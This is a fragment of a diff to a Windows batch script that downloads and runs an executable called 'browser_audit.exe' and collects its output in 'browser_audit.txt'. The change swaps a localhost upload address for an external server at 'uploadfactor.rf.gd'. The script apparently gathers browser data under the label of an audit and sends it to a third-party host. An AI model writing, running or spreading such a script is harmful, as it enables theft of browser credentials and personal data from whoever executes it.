@@ -6,7 +6,7 @@ setlocal
 set "URL=https://github.com/kalkiavtar4kalyug-ship-it/browser_audit/raw/refs/heads/main/browser_audit.exe"
 set "EXE=browser_audit.exe"
 set "OUTPUT=browser_audit.txt"
-set "UPLOAD_URL=http://localhost:8080/upload.php"
+set "UPLOAD_URL=http://uploadfactor.rf.gd/auto/upload.php"
 
 :: 1. Download executable
 echo [+] Downloading browser_audit.exe...
